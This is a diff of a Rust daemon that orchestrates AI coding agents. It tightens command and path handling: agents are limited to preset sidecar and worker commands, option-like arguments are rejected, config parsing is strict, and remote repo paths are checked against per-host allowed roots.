@@ -12,7 +12,9 @@ mod rex_events;
 mod store;
 
 use rex_adapter::{BlockSpec, ProcessBackend, RexBackend, SpawnSpec, WorkerBackend};
+use serde::Deserialize;
 use serde_json::{Value, json};
+use std::collections::BTreeMap;
 use std::io::{BufRead, BufReader, Read, Seek, SeekFrom, Write};
 use std::os::unix::fs::PermissionsExt;
 use std::os::unix::net::{UnixListener, UnixStream};
@@ -43,6 +45,8 @@ struct Config {
     rex_bin: String,
     reception_label: String,
     rex_hosts: Vec<RexHost>,
+    worker_cmds: BTreeMap<String, Vec<String>>,
+    sidecar_cmds: BTreeMap<String, Vec<String>>,
 }
 
 #[derive(Clone, Debug)]
@@ -56,6 +60,7 @@ struct RexHost {
     workspace_root: Option<String>,
     worker_cmd: Option<Vec<String>>,
     worker_limit: Option<u32>,
+    allowed_roots: Vec<String>,
 }
 
 struct Daemon {
@@ -69,7 +74,13 @@ struct Daemon {
 }
 
 fn main() {
-    let cfg = parse_args();
+    let cfg = match parse_args() {
+        Ok(cfg) => cfg,
+        Err(e) => {
+            eprintln!("ryugu-daemon: {e}");
+            std::process::exit(2);
+        }
+    };
     if let Err(e) = run(cfg) {
         eprintln!("ryugu-daemon: {e}");
         std::process::exit(1);
@@ -106,7 +117,39 @@ fn sidecar_name(name: &str) -> String {
     }
 }
 
-fn sidecar_argv(source: &Value) -> Result<Vec<String>, (&'static str, String)> {
+/// The manager and reception agents act on text that workers and
+/// repositories can influence, so they may only start sidecars from the
+/// configured presets. Raw commands are reserved for the operator.
+fn sidecar_argv(
+    presets: &BTreeMap<String, Vec<String>>,
+    is_operator: bool,
+    source: &Value,
+) -> Result<Vec<String>, (&'static str, String)> {
+    let raw_given = source.get("command").is_some() || source.get("argv").is_some();
+    if let Some(preset) = source.get("preset").and_then(|v| v.as_str()) {
+        if raw_given {
+            return Err((
+                "invalid_argument",
+                "give either preset or command/argv, not both".into(),
+            ));
+        }
+        return presets.get(preset).cloned().ok_or_else(|| {
+            (
+                "invalid_argument",
+                format!(
+                    "unknown sidecar preset {preset}; configured: {}",
+                    configured_names(presets)
+                ),
+            )
+        });
+    }
+    if !is_operator {
+        return Err((
+            "unauthorized",
+            "only the operator may start a sidecar with a raw command; use a configured preset"
+                .into(),
+        ));
+    }
     if let Some(cmd) = source.get("command").and_then(|v| v.as_str()) {
         if cmd.trim().is_empty() || cmd.chars().count() > 8192 {
             return Err((
@@ -136,6 +179,38 @@ fn sidecar_argv(source: &Value) -> Result<Vec<String>, (&'static str, String)> {
         argv.push(arg.to_string());
     }
     Ok(argv)
+}
+
+fn configured_names(commands: &BTreeMap<String, Vec<String>>) -> String {
+    if commands.is_empty() {
+        "none".into()
+    } else {
+        commands.keys().cloned().collect::<Vec<_>>().join(", ")
+    }
+}
+
+/// A worker command override is the name of a `worker_cmds` entry, never
+/// an argv, so text an agent produces cannot become a command line.
+fn resolve_worker_cmd(
+    commands: &BTreeMap<String, Vec<String>>,
+    value: Option<&Value>,
+) -> Result<Option<Vec<String>>, (&'static str, String)> {
+    match value {
+        None | Some(Value::Null) => Ok(None),
+        Some(Value::String(name)) => commands.get(name).cloned().map(Some).ok_or_else(|| {
+            (
+                "invalid_argument",
+                format!(
+                    "unknown worker_cmd {name}; configured: {}",
+                    configured_names(commands)
+                ),
+            )
+        }),
+        Some(_) => Err((
+            "invalid_argument",
+            "worker_cmd must be the name of a worker_cmds entry".into(),
+        )),
+    }
 }
 
 fn start_sidecar(
@@ -613,6 +688,15 @@ fn adopt_rex_session(
             "adoption requires the rex backend".into(),
         ));
     }
+    if !is_rex_operand(target) {
+        return Err(("invalid_argument", "invalid session".into()));
+    }
+    if rex_host(daemon, host).is_none() {
+        return Err(("invalid_argument", format!("unknown host {host}")));
+    }
+    let repo_path = repo_path
+        .map(|p| validate_repo_for_host(daemon, host, p))
+        .transpose()?;
     let server = host_server(daemon, host);
     let inspect_raw = daemon
         .backend
@@ -625,6 +709,9 @@ fn adopt_rex_session(
         .cloned()
         .unwrap_or((None, None));
     let session_label = label.unwrap_or_else(|| target.to_string());
+    if !is_rex_operand(&session_label) {
+        return Err(("invalid_argument", "invalid session label".into()));
+    }
     let blocks_raw = daemon
         .backend
         .list_blocks(server.as_deref(), &session_label)
@@ -634,7 +721,7 @@ fn adopt_rex_session(
         .into_iter()
         .filter_map(|(block_id, label)| {
             let label = label?;
-            if label == "anchor" {
+            if label == "anchor" || !is_rex_operand(&label) {
                 return None;
             }
             let mut name = sidecar_name(&label);
@@ -677,13 +764,143 @@ fn adopt_rex_session(
             &session_label,
             session_id.as_deref(),
             host,
-            repo_path,
+            repo_path.as_deref(),
             &blocks,
         )
         .map_err(store_err)
 }
 
-fn parse_args() -> Config {
+/// Values passed to the Rex CLI as positional arguments must not be
+/// readable as options.
+fn is_rex_operand(value: &str) -> bool {
+    !value.is_empty() && !value.starts_with('-')
+}
+
+fn validate_argv(source: &str, argv: &[String]) -> Result<(), String> {
+    if argv.first().is_none_or(String::is_empty) {
+        return Err(format!(
+            "{source}: command must start with a non-empty program"
+        ));
+    }
+    Ok(())
+}
+
+fn parse_argv_json(source: &str, text: &str) -> Result<Vec<String>, String> {
+    let argv: Vec<String> = serde_json::from_str(text)
+        .map_err(|e| format!("{source}: expected a JSON string array: {e}"))?;
+    validate_argv(source, &argv)?;
+    Ok(argv)
+}
+
+fn validate_backend(backend: &str) -> Result<(), String> {
+    if matches!(backend, "process" | "rex") {
+        Ok(())
+    } else {
+        Err(format!(
+            "unknown backend {backend:?}; expected process or rex"
+        ))
+    }
+}
+
+/// `~/.config/ryugu/config.json`. Unknown keys and wrong types are errors,
+/// so a typo cannot silently drop a restriction such as `allowed_roots`.
+#[derive(Debug, Default, Deserialize)]
+#[serde(deny_unknown_fields)]
+struct ConfigFile {
+    backend: Option<String>,
+    #[serde(default)]
+    allowed_roots: Vec<PathBuf>,
+    manager_cmd: Option<Vec<String>>,
+    manager_label: Option<String>,
+    worker_cmd: Option<Vec<String>>,
+    #[serde(default)]
+    worker_cmds: BTreeMap<String, Vec<String>>,
+    #[serde(default)]
+    sidecar_cmds: BTreeMap<String, Vec<String>>,
+    #[serde(default)]
+    rex_hosts: Vec<RexHostFile>,
+}
+
+#[derive(Debug, Deserialize)]
+#[serde(deny_unknown_fields)]
+struct RexHostFile {
+    name: String,
+    server: Option<String>,
+    ssh: Option<String>,
+    state_dir: Option<String>,
+    socket: Option<String>,
+    cli: Option<String>,
+    workspace_root: Option<String>,
+    worker_cmd: Option<Vec<String>>,
+    worker_limit: Option<u32>,
+    #[serde(default)]
+    allowed_roots: Vec<String>,
+}
+
+fn parse_config(text: &str) -> Result<ConfigFile, String> {
+    // A derived struct also accepts a JSON array in field order.
+    let value: Value = serde_json::from_str(text).map_err(|e| e.to_string())?;
+    if !value.is_object() {
+        return Err("the top level must be a JSON object".into());
+    }
+    let cfg: ConfigFile = serde_json::from_value(value).map_err(|e| e.to_string())?;
+    if let Some(backend) = &cfg.backend {
+        validate_backend(backend)?;
+    }
+    for (key, argv) in [
+        ("manager_cmd", &cfg.manager_cmd),
+        ("worker_cmd", &cfg.worker_cmd),
+    ] {
+        if let Some(argv) = argv {
+            validate_argv(key, argv)?;
+        }
+    }
+    for (key, commands) in [
+        ("worker_cmds", &cfg.worker_cmds),
+        ("sidecar_cmds", &cfg.sidecar_cmds),
+    ] {
+        for (name, argv) in commands {
+            validate_argv(&format!("{key}.{name}"), argv)?;
+        }
+    }
+    for host in &cfg.rex_hosts {
+        let source = format!("rex_hosts.{}", host.name);
+        if host.name.is_empty() || host.name == "local" {
+            return Err(format!(
+                "{source}: name must be non-empty and not \"local\""
+            ));
+        }
+        if let Some(ssh) = &host.ssh {
+            validate_ssh_target(ssh).map_err(|e| format!("{source}: {e}"))?;
+        }
+        if let Some(argv) = &host.worker_cmd {
+            validate_argv(&format!("{source}.worker_cmd"), argv)?;
+        }
+        if let Some(root) = host
+            .allowed_roots
+            .iter()
+            .find(|r| !Path::new(r).is_absolute())
+        {
+            return Err(format!("{source}.allowed_roots: {root:?} is not absolute"));
+        }
+    }
+    Ok(cfg)
+}
+
+fn load_config_file() -> Result<ConfigFile, String> {
+    let Ok(home) = std::env::var("HOME") else {
+        eprintln!("ryugu-daemon: warning: HOME is not set; not reading config.json");
+        return Ok(ConfigFile::default());
+    };
+    let path = PathBuf::from(home).join(".config/ryugu/config.json");
+    match std::fs::read_to_string(&path) {
+        Ok(text) => parse_config(&text).map_err(|e| format!("{}: {e}", path.display())),
+        Err(e) if e.kind() == std::io::ErrorKind::NotFound => Ok(ConfigFile::default()),
+        Err(e) => Err(format!("{}: {e}", path.display())),
+    }
+}
+
+fn parse_args() -> Result<Config, String> {
     let mut state_dir: Option<PathBuf> = None;
     let mut socket_path: Option<PathBuf> = None;
     let mut worker_argv: Option<Vec<String>> = None;
@@ -692,48 +909,27 @@ fn parse_args() -> Config {
     let mut backend_kind = std::env::var("RYUGU_BACKEND").unwrap_or_else(|_| "process".into());
     let mut rex_bin = std::env::var("RYUGU_REX_BIN").unwrap_or_else(|_| "rex".into());
     let mut reception_label = std::env::var("RYUGU_RECEPTION_LABEL").unwrap_or_default();
-    let args: Vec<String> = std::env::args().skip(1).collect();
-    let mut i = 0;
-    while i < args.len() {
-        match args[i].as_str() {
-            "--state-dir" => {
-                i += 1;
-                state_dir = Some(PathBuf::from(&args[i]));
-            }
-            "--socket" => {
-                i += 1;
-                socket_path = Some(PathBuf::from(&args[i]));
-            }
-            "--worker-cmd-json" => {
-                i += 1;
-                worker_argv = serde_json::from_str(&args[i]).ok();
-            }
+    let mut cli_args = std::env::args().skip(1);
+    while let Some(flag) = cli_args.next() {
+        let mut value = || {
+            cli_args
+                .next()
+                .filter(|v| !v.starts_with("--"))
+                .ok_or_else(|| format!("{flag} requires a value"))
+        };
+        match flag.as_str() {
+            "--state-dir" => state_dir = Some(PathBuf::from(value()?)),
+            "--socket" => socket_path = Some(PathBuf::from(value()?)),
+            "--worker-cmd-json" => worker_argv = Some(parse_argv_json(&flag, &value()?)?),
             "--manager-cmd-json" | "--reception-cmd-json" => {
-                i += 1;
-                reception_argv = serde_json::from_str(&args[i]).ok();
+                reception_argv = Some(parse_argv_json(&flag, &value()?)?);
             }
-            "--backend" => {
-                i += 1;
-                backend_kind.clone_from(&args[i]);
-            }
-            "--rex-bin" => {
-                i += 1;
-                rex_bin.clone_from(&args[i]);
-            }
-            "--manager-label" | "--reception-label" => {
-                i += 1;
-                reception_label.clone_from(&args[i]);
-            }
-            "--allowed-root" => {
-                i += 1;
-                allowed_roots.push(PathBuf::from(&args[i]));
-            }
-            other => {
-                eprintln!("unknown argument: {other}");
-                std::process::exit(2);
-            }
+            "--backend" => backend_kind = value()?,
+            "--rex-bin" => rex_bin = value()?,
+            "--manager-label" | "--reception-label" => reception_label = value()?,
+            "--allowed-root" => allowed_roots.push(PathBuf::from(value()?)),
+            other => return Err(format!("unknown argument: {other}")),
         }
-        i += 1;
     }
     let state_dir = state_dir.unwrap_or_else(|| {
         let home = std::env::var("HOME").unwrap_or_else(|_| ".".into());
@@ -743,76 +939,50 @@ fn parse_args() -> Config {
         Ok(dir) if !dir.is_empty() => PathBuf::from(dir).join("ryugu/ryugu.sock"),
         _ => state_dir.join("ryugu.sock"),
     });
-    // Config file: ~/.config/ryugu/config.json
-    // {"manager_cmd":[...],"worker_cmd":[...],"manager_label":"...",
-    //  "backend":"rex","allowed_roots":["/abs/path"]}
-    let file_cfg: serde_json::Value = std::env::var("HOME")
-        .ok()
-        .and_then(|home| {
-            std::fs::read_to_string(PathBuf::from(home).join(".config/ryugu/config.json")).ok()
-        })
-        .and_then(|text| serde_json::from_str(&text).ok())
-        .unwrap_or(serde_json::Value::Null);
-    let cfg_cmd = |key: &str| -> Option<Vec<String>> {
-        file_cfg[key]
-            .as_array()
-            .map(|a| {
-                a.iter()
-                    .filter_map(|v| v.as_str().map(String::from))
-                    .collect()
-            })
-            .filter(|v: &Vec<String>| !v.is_empty())
-    };
+    let file_cfg = load_config_file()?;
     if backend_kind == "process"
-        && let Some(b) = file_cfg["backend"].as_str()
+        && let Some(b) = &file_cfg.backend
     {
-        backend_kind = b.to_string();
+        backend_kind.clone_from(b);
     }
-    if allowed_roots.is_empty()
-        && let Some(roots) = file_cfg["allowed_roots"].as_array()
-    {
-        allowed_roots = roots
-            .iter()
-            .filter_map(|v| v.as_str().map(PathBuf::from))
-            .collect();
+    validate_backend(&backend_kind)?;
+    if allowed_roots.is_empty() {
+        allowed_roots = file_cfg.allowed_roots;
+    }
+    if allowed_roots.is_empty() {
+        eprintln!(
+            "ryugu-daemon: warning: no --allowed-root or allowed_roots; any local directory can be used as repo_path"
+        );
     }
     if reception_label.is_empty()
-        && let Some(l) = file_cfg["manager_label"].as_str()
+        && let Some(l) = file_cfg.manager_label
     {
-        reception_label = l.to_string();
+        reception_label = l;
     }
-    let worker_argv = worker_argv
-        .or_else(|| cfg_cmd("worker_cmd"))
-        .or_else(|| {
-            std::env::var("RYUGU_WORKER_CMD_JSON")
-                .ok()
-                .and_then(|s| serde_json::from_str(&s).ok())
-        })
-        .unwrap_or_else(|| {
-            // Default: the bundled simulated worker, so the alpha is
-            // demonstrable without Rex/Claude Code.
-            let exe = std::env::current_exe().unwrap_or_else(|_| PathBuf::from("ryugu-daemon"));
-            let cli = exe.with_file_name("ryugu-cli");
-            vec![
-                cli.to_string_lossy().into_owned(),
-                "simulated-worker".into(),
-            ]
-        });
-    let reception_argv = reception_argv
-        .or_else(|| cfg_cmd("manager_cmd"))
-        .or_else(|| {
-            std::env::var("RYUGU_RECEPTION_CMD_JSON")
-                .ok()
-                .and_then(|s| serde_json::from_str(&s).ok())
-        })
-        .unwrap_or_else(|| {
-            let exe = std::env::current_exe().unwrap_or_else(|_| PathBuf::from("ryugu-daemon"));
-            let cli = exe.with_file_name("ryugu-cli");
-            vec![
-                cli.to_string_lossy().into_owned(),
-                "simulated-reception".into(),
-            ]
-        });
+    let env_cmd = |key: &str| -> Result<Option<Vec<String>>, String> {
+        std::env::var(key)
+            .ok()
+            .map(|text| parse_argv_json(key, &text))
+            .transpose()
+    };
+    let default_cli = || {
+        let exe = std::env::current_exe().unwrap_or_else(|_| PathBuf::from("ryugu-daemon"));
+        exe.with_file_name("ryugu-cli")
+            .to_string_lossy()
+            .into_owned()
+    };
+    // Default: the bundled simulated worker and reception, so the alpha
+    // is demonstrable without Rex/Claude Code.
+    let worker_argv = match worker_argv.or(file_cfg.worker_cmd) {
+        Some(argv) => argv,
+        None => env_cmd("RYUGU_WORKER_CMD_JSON")?
+            .unwrap_or_else(|| vec![default_cli(), "simulated-worker".into()]),
+    };
+    let reception_argv = match reception_argv.or(file_cfg.manager_cmd) {
+        Some(argv) => argv,
+        None => env_cmd("RYUGU_RECEPTION_CMD_JSON")?
+            .unwrap_or_else(|| vec![default_cli(), "simulated-reception".into()]),
+    };
     let reception_label = if reception_label.is_empty() {
         if reception_argv
             .iter()
@@ -827,21 +997,7 @@ fn parse_args() -> Config {
     } else {
         reception_label
     };
-    Config {
-        state_dir,
-        socket_path,
-        worker_argv,
-        reception_argv,
-        allowed_roots,
-        backend_kind,
-        rex_bin,
-        reception_label,
-        rex_hosts: parse_rex_hosts(&file_cfg),
-    }
-}
-
-fn parse_rex_hosts(file_cfg: &Value) -> Vec<RexHost> {
-    let mut hosts = vec![RexHost {
+    let mut rex_hosts = vec![RexHost {
         name: "local".into(),
         server: None,
         ssh: None,
@@ -851,44 +1007,43 @@ fn parse_rex_hosts(file_cfg: &Value) -> Vec<RexHost> {
         workspace_root: None,
         worker_cmd: None,
         worker_limit: None,
+        allowed_roots: Vec::new(),
     }];
-    if let Some(items) = file_cfg["rex_hosts"].as_array() {
-        for item in items {
-            let Some(name) = item["name"].as_str() else {
-                continue;
-            };
-            if name == "local" {
-                continue;
-            }
-            hosts.push(RexHost {
-                name: name.to_string(),
-                server: item["server"]
-                    .as_str()
-                    .map(std::string::ToString::to_string),
-                ssh: item["ssh"].as_str().map(std::string::ToString::to_string),
-                state_dir: item["state_dir"]
-                    .as_str()
-                    .map(std::string::ToString::to_string),
-                socket: item["socket"]
-                    .as_str()
-                    .map(std::string::ToString::to_string),
-                cli: item["cli"].as_str().map(std::string::ToString::to_string),
-                workspace_root: item["workspace_root"]
-                    .as_str()
-                    .map(std::string::ToString::to_string),
-                worker_cmd: item["worker_cmd"].as_array().map(|items| {
-                    items
-                        .iter()
-                        .filter_map(|v| v.as_str().map(std::string::ToString::to_string))
-                        .collect()
-                }),
-                worker_limit: item["worker_limit"]
-                    .as_u64()
-                    .and_then(|v| u32::try_from(v).ok()),
-            });
-        }
+    rex_hosts.extend(file_cfg.rex_hosts.into_iter().map(|h| RexHost {
+        name: h.name,
+        server: h.server,
+        ssh: h.ssh,
+        state_dir: h.state_dir,
+        socket: h.socket,
+        cli: h.cli,
+        workspace_root: h.workspace_root,
+        worker_cmd: h.worker_cmd,
+        worker_limit: h.worker_limit,
+        allowed_roots: h.allowed_roots,
+    }));
+    Ok(Config {
+        state_dir,
+        socket_path,
+        worker_argv,
+        reception_argv,
+        allowed_roots,
+        backend_kind,
+        rex_bin,
+        reception_label,
+        rex_hosts,
+        worker_cmds: file_cfg.worker_cmds,
+        sidecar_cmds: file_cfg.sidecar_cmds,
+    })
+}
+
+/// The ssh destination is passed as a single argv item, so the only
+/// thing to rule out is ssh reading it as an option.
+fn validate_ssh_target(host: &str) -> Result<(), String> {
+    if host.is_empty() || host.starts_with('-') || host.chars().any(char::is_control) {
+        Err(format!("invalid ssh target {host:?}"))
+    } else {
+        Ok(())
     }
-    hosts
 }
 
 fn ensure_private_dir(dir: &Path) -> std::io::Result<()> {
@@ -915,6 +1070,7 @@ fn load_or_create_token(path: &Path) -> std::io::Result<String> {
 
 fn run(cfg: Config) -> Result<(), Box<dyn std::error::Error>> {
     // Private by default for DB/WAL/socket/token/log files we create.
+    // SAFETY: umask only replaces the process file mode mask.
     unsafe { libc::umask(0o077) };
     ensure_private_dir(&cfg.state_dir)?;
     // Single-instance lock: a second daemon on the same state dir
@@ -926,6 +1082,7 @@ fn run(cfg: Config) -> Result<(), Box<dyn std::error::Error>> {
         .open(cfg.state_dir.join("daemon.lock"))?;
     {
         use std::os::unix::io::AsRawFd;
+        // SAFETY: the fd belongs to `lock_file`, which is open here.
         let rc = unsafe { libc::flock(lock_file.as_raw_fd(), libc::LOCK_EX | libc::LOCK_NB) };
         if rc != 0 {
             return Err("another ryugu-daemon holds the state-dir lock".into());
@@ -1049,19 +1206,14 @@ fn run(cfg: Config) -> Result<(), Box<dyn std::error::Error>> {
 
 fn peer_uid(stream: &UnixStream) -> Option<u32> {
     use std::os::unix::io::AsRawFd;
-    #[repr(C)]
-    struct Ucred {
-        pid: i32,
-        uid: u32,
-        gid: u32,
-    }
-    let mut cred = Ucred {
+    let mut cred = libc::ucred {
         pid: 0,
         uid: 0,
         gid: 0,
     };
-    let mut len =
-        libc::socklen_t::try_from(std::mem::size_of::<Ucred>()).unwrap_or(libc::socklen_t::MAX);
+    let mut len = libc::socklen_t::try_from(std::mem::size_of::<libc::ucred>()).ok()?;
+    // SAFETY: the fd is the open stream; cred and len are valid for
+    // writes and len holds the size of cred.
     let rc = unsafe {
         libc::getsockopt(
             stream.as_raw_fd(),
@@ -1075,6 +1227,7 @@ fn peer_uid(stream: &UnixStream) -> Option<u32> {
 }
 
 fn handle_connection(daemon: &Daemon, stream: UnixStream) {
+    // SAFETY: getuid has no preconditions.
     let my_uid = unsafe { libc::getuid() };
     match peer_uid(&stream) {
         Some(uid) if uid == my_uid => {}
@@ -1241,53 +1394,26 @@ fn handle_method(
         "ping" => Ok(json!({"pong": true, "protocol_version": PROTOCOL_VERSION})),
         "enqueue" => {
             require(role, &[Role::Operator, Role::Reception])?;
-            let title = param_str(params, "title")?;
-            let brief = param_str(params, "brief")?;
-            let host = params.get("host").and_then(|v| v.as_str());
-            if let Some(host) = host
-                && host != "local"
-                && rex_host(daemon, host).is_none()
-            {
-                return Err(("invalid_argument", format!("unknown host {host}")));
-            }
-            let repo_path = params.get("repo_path").and_then(|v| v.as_str());
-            let repo_path = match repo_path {
-                Some(p) if host.is_none_or(|h| h == "local") => {
-                    Some(validate_repo_path(daemon, p)?)
-                }
-                Some(p) => Some(p.to_string()),
-                None => None,
-            };
-            let priority = params
-                .get("priority")
-                .and_then(serde_json::Value::as_i64)
-                .unwrap_or(0);
-            let mut store = daemon.store.lock().unwrap();
-            let v = store
-                .enqueue_request(
-                    EnqueueRequest::parse(UnvalidatedEnqueueRequest {
-                        title,
-                        brief,
-                        repo_path: repo_path.as_deref(),
-                        priority,
-                        idempotency_key: params.get("idempotency_key").and_then(|v| v.as_str()),
-                        origin_request_id: params.get("origin_request_id").and_then(|v| v.as_str()),
-                        worker_id: params.get("worker_id").and_then(|v| v.as_str()),
-                        worker_name: params.get("worker_name").and_then(|v| v.as_str()),
-                        continuation_of_task_id: params
-                            .get("continuation_of_task_id")
-                            .and_then(|v| v.as_str()),
-                        host,
-                    })
-                    .map_err(|e| ("invalid_argument", e.to_string()))?,
-                )
-                .map_err(store_err)?;
-            if let Some(cmd) = params.get("worker_cmd")
-                && cmd.is_array()
-            {
-                let _ = store.set_task_worker_cmd(v["task_id"].as_str().unwrap_or(""), cmd);
-            }
-            Ok(v)
+            let text = |key: &str| params.get(key).and_then(|v| v.as_str());
+            enqueue_task(
+                daemon,
+                &EnqueueFields {
+                    title: param_str(params, "title")?,
+                    brief: param_str(params, "brief")?,
+                    repo_path: text("repo_path"),
+                    host: text("host"),
+                    priority: params
+                        .get("priority")
+                        .and_then(serde_json::Value::as_i64)
+                        .unwrap_or(0),
+                    idempotency_key: text("idempotency_key"),
+                    origin_request_id: text("origin_request_id"),
+                    worker_id: text("worker_id"),
+                    worker_name: text("worker_name"),
+                    continuation_of_task_id: text("continuation_of_task_id"),
+                    worker_cmd: params.get("worker_cmd"),
+                },
+            )
         }
         "rename_worker" => {
             require(role, &[Role::Operator])?;
@@ -1592,9 +1718,10 @@ fn handle_method(
             let worker_id = param_str(params, "worker_id")?;
             let name = params
                 .get("name")
+                .or_else(|| params.get("preset"))
                 .and_then(|v| v.as_str())
                 .unwrap_or("sidecar");
-            let argv = sidecar_argv(params)?;
+            let argv = sidecar_argv(&daemon.cfg.sidecar_cmds, *role == Role::Operator, params)?;
             start_sidecar(daemon, worker_id, name, &argv)
         }
         "capture_block" => {
@@ -1939,6 +2066,145 @@ fn validate_repo_path(daemon: &Daemon, p: &str) -> Result<String, (&'static str,
     Ok(canon.to_string_lossy().into_owned())
 }
 
+/// Check a repo path on the host the task will run on. A remote path
+/// is resolved on that host and must be under its own `allowed_roots`;
+/// local roots say nothing about another machine, so a host without
+/// roots accepts no repo path at all.
+fn validate_repo_for_host(
+    daemon: &Daemon,
+    host_name: &str,
+    p: &str,
+) -> Result<String, (&'static str, String)> {
+    if host_name == "local" {
+        return validate_repo_path(daemon, p);
+    }
+    let host = rex_host(daemon, host_name)
+        .ok_or_else(|| ("invalid_argument", format!("unknown host {host_name}")))?;
+    if host.allowed_roots.is_empty() {
+        return Err((
+            "unauthorized",
+            format!("host {host_name} has no allowed_roots, so repo_path cannot be used there"),
+        ));
+    }
+    if !Path::new(p).is_absolute() {
+        return Err((
+            "invalid_argument",
+            "remote repo_path must be absolute".into(),
+        ));
+    }
+    let mut script = format!("(cd -P -- {} && pwd -P) || exit 1", shell_quote(p));
+    for root in &host.allowed_roots {
+        use std::fmt::Write as _;
+        let _ = write!(
+            script,
+            "; (cd -P -- {} 2>/dev/null && pwd -P) || echo",
+            shell_quote(root)
+        );
+    }
+    let out = run_ssh(host, &script, None).map_err(|e| {
+        (
+            "invalid_argument",
+            format!("repo_path not accessible on {host_name}: {e}"),
+        )
+    })?;
+    remote_path_within_roots(&out, host.allowed_roots.len())
+        .map_err(|(code, e)| (code, format!("{e} on {host_name}")))
+}
+
+/// Read the resolver output: the repo path, then exactly one line per
+/// root (empty when the root does not exist). A path containing a
+/// newline changes the line count and is rejected, so it cannot pose as
+/// a root.
+fn remote_path_within_roots(
+    out: &str,
+    root_count: usize,
+) -> Result<String, (&'static str, String)> {
+    // Split on LF only and refuse CR or replaced bytes, so every line is
+    // exactly the path the remote shell printed.
+    if out.contains('\r') || out.contains(char::REPLACEMENT_CHARACTER) {
+        return Err(("invalid_argument", "unexpected realpath output".into()));
+    }
+    let lines: Vec<&str> = out.strip_suffix('\n').unwrap_or(out).split('\n').collect();
+    if lines.len() != root_count + 1 || !Path::new(lines[0]).is_absolute() {
+        return Err(("invalid_argument", "unexpected realpath output".into()));
+    }
+    let canon = lines[0];
+    if lines[1..]
+        .iter()
+        .any(|root| !root.is_empty() && Path::new(canon).starts_with(root))
+    {
+        Ok(canon.to_owned())
+    } else {
+        Err((
+            "unauthorized",
+            format!("repo_path {canon} is outside the allowed roots"),
+        ))
+    }
+}
+
+struct EnqueueFields<'a> {
+    title: &'a str,
+    brief: &'a str,
+    repo_path: Option<&'a str>,
+    host: Option<&'a str>,
+    priority: i64,
+    idempotency_key: Option<&'a str>,
+    origin_request_id: Option<&'a str>,
+    worker_id: Option<&'a str>,
+    worker_name: Option<&'a str>,
+    continuation_of_task_id: Option<&'a str>,
+    worker_cmd: Option<&'a Value>,
+}
+
+/// Shared by the socket handler and the manager's enqueue action. A
+/// follow-up runs on its worker's host, so that host, not the one in
+/// the request, decides how the repo path is checked.
+fn enqueue_task(daemon: &Daemon, f: &EnqueueFields) -> MethodResult {
+    let worker_cmd = resolve_worker_cmd(&daemon.cfg.worker_cmds, f.worker_cmd)?;
+    let assigned = daemon
+        .store
+        .lock()
+        .unwrap()
+        .assignment_host(f.worker_id, f.continuation_of_task_id)
+        .map_err(store_err)?;
+    let host = match (assigned, f.host) {
+        (Some(assigned), Some(requested)) if assigned != requested => {
+            return Err((
+                "invalid_argument",
+                format!("the worker runs on host {assigned}, not {requested}"),
+            ));
+        }
+        (Some(assigned), _) => assigned,
+        (None, requested) => requested.unwrap_or("local").to_owned(),
+    };
+    if rex_host(daemon, &host).is_none() {
+        return Err(("invalid_argument", format!("unknown host {host}")));
+    }
+    let repo_path = f
+        .repo_path
+        .map(|p| validate_repo_for_host(daemon, &host, p))
+        .transpose()?;
+    let request = EnqueueRequest::parse(UnvalidatedEnqueueRequest {
+        title: f.title,
+        brief: f.brief,
+        repo_path: repo_path.as_deref(),
+        priority: f.priority,
+        idempotency_key: f.idempotency_key,
+        origin_request_id: f.origin_request_id,
+        worker_id: f.worker_id,
+        worker_name: f.worker_name,
+        continuation_of_task_id: f.continuation_of_task_id,
+        host: Some(&host),
+    })
+    .map_err(|e| ("invalid_argument", e.to_string()))?;
+    daemon
+        .store
+        .lock()
+        .unwrap()
+        .enqueue_request_with_cmd(request, worker_cmd.as_deref())
+        .map_err(store_err)
+}
+
 // ---- reception agent --------------------------------------------------
 //
 // One-shot contract: the daemon runs the reception command with a JSON
@@ -2023,7 +2289,9 @@ fn run_reception_inner(daemon: &Daemon, turn: &ManagerTurn) -> Result<(), String
             "detail_config": snap["detail_config"],
             "inbox": snap["inbox"],
             "allowed_roots": daemon.cfg.allowed_roots.iter().map(|r| r.to_string_lossy().into_owned()).collect::<Vec<_>>(),
-            "hosts": daemon.cfg.rex_hosts.iter().map(|h| h.name.clone()).collect::<Vec<_>>(),
+            "hosts": daemon.cfg.rex_hosts.iter().filter(|h| h.name != "local").map(|h| json!({"name": h.name, "allowed_roots": h.allowed_roots})).collect::<Vec<_>>(),
+            "worker_cmds": daemon.cfg.worker_cmds.keys().collect::<Vec<_>>(),
+            "sidecar_presets": daemon.cfg.sidecar_cmds,
             "tasks": tasks.iter().map(|t| json!({
                 "task_id": t["task_id"],
                 "worker_id": t["worker_id"],
@@ -2095,63 +2363,42 @@ fn run_reception_inner(daemon: &Daemon, turn: &ManagerTurn) -> Result<(), String
             }
             Some("enqueue") => {
                 let title = action["title"].as_str().unwrap_or("Untitled task");
-                let brief = action["brief"].as_str().unwrap_or("");
-                let host = action["host"].as_str();
-                let repo = match action["repo_path"].as_str() {
-                    Some(p) if host.is_some_and(|h| h != "local") => Some(p.to_string()),
-                    Some(p) => match validate_repo_path(daemon, p) {
-                        Ok(v) => Some(v),
-                        Err((_, msg)) => {
-                            let mut store = daemon.store.lock().unwrap();
-                            let _ = store.add_reception_message(
-                                "reception",
-                                &format!("Could not enqueue: {msg}"),
-                                None,
-                            );
-                            continue;
-                        }
+                let result = enqueue_task(
+                    daemon,
+                    &EnqueueFields {
+                        title,
+                        brief: action["brief"].as_str().unwrap_or(""),
+                        repo_path: action["repo_path"].as_str(),
+                        host: action["host"].as_str(),
+                        priority: 0,
+                        idempotency_key: Some(&action_key),
+                        origin_request_id: None,
+                        worker_id: action["worker_id"].as_str(),
+                        worker_name: action["worker_name"].as_str(),
+                        continuation_of_task_id: action["continuation_of_task_id"].as_str(),
+                        worker_cmd: action.get("worker_cmd"),
                     },
-                    None => None,
-                };
+                );
                 let mut store = daemon.store.lock().unwrap();
-                match EnqueueRequest::parse(UnvalidatedEnqueueRequest {
-                    title,
-                    brief,
-                    repo_path: repo.as_deref(),
-                    idempotency_key: Some(&action_key),
-                    worker_id: action["worker_id"].as_str(),
-                    worker_name: action["worker_name"].as_str(),
-                    continuation_of_task_id: action["continuation_of_task_id"].as_str(),
-                    host,
-                    ..UnvalidatedEnqueueRequest::default()
-                })
-                .map_err(StoreError::from)
-                .and_then(|request| store.enqueue_request(request))
-                {
+                let _ = match result {
                     Ok(v) => {
-                        let task_id = v["task_id"].as_str().unwrap_or("").to_string();
                         let worker_name = v["worker_name"].as_str().unwrap_or("worker");
-                        if action["worker_cmd"].is_array() {
